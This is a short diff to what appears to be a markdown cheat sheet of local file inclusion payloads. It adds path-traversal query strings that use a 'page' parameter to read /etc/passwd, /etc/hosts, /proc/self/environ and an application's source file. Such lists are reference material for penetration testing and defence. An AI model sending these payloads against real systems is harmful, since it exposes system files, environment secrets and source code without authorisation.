@@ -20,6 +20,10 @@
 
 # /proc/self/environ LFI
 ?page=/proc/self/environ
+?page=../../../../../../etc/passwd
+?page=../../../../../../etc/hosts
+?page=../../../../../../proc/self/environ
+?page=../../../../../../proc/self/cwd/app.py
 ```
 
 ```text
